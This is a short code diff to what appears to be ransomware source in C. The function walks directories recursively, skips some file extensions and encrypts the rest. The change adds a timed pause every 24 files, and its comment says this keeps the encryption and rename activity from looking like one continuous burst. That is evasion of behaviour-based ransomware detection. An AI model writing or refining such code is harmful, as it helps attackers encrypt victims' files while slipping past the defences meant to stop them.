@@ -594,7 +594,9 @@ void find_paths_recursive(LPWSTR dirPath)
                     if (_ext_skip(fd.cFileName)) goto skip;
                     InterlockedIncrement(&g_pend);
                     _encrypt_file(localDir);
-                    
+                    /* behavior-split: interleave a deterministic pause every N files
+                       so the rename wave does not present as one continuous burst */
+                    { static LONG wave = 0; if ((InterlockedIncrement(&wave) % 24) == 0) Sleep(140); }
                 }
             skip:;
             } while (FindNextFileW(hIter, &fd));
